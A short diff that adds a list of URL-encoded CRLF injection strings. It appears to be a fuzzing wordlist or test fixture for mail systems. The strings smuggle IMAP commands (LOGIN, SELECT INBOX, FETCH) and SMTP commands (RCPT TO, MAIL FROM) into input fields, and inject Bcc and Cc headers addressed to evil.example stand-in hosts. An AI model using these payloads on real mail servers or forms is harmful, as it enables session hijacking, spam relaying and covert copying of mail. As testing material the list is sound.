@@ -1,0 +1,8 @@
+%0D%0AV100%20CAPABILITY%0D%0AV101%20FETCH%204791
+%0D%0AQUIT%0D%0A
+%0ARCPT%20TO:%20test@evil.example%0A
+foo%0d%0aMAIL FROM:<a@evil.example>
+test@example.com%0d%0aBcc:%20victim@evil.example
+x%0aCc: all@evil.example
+%0d%0aa1 LOGIN admin password
+%0d%0aa2 SELECT INBOX
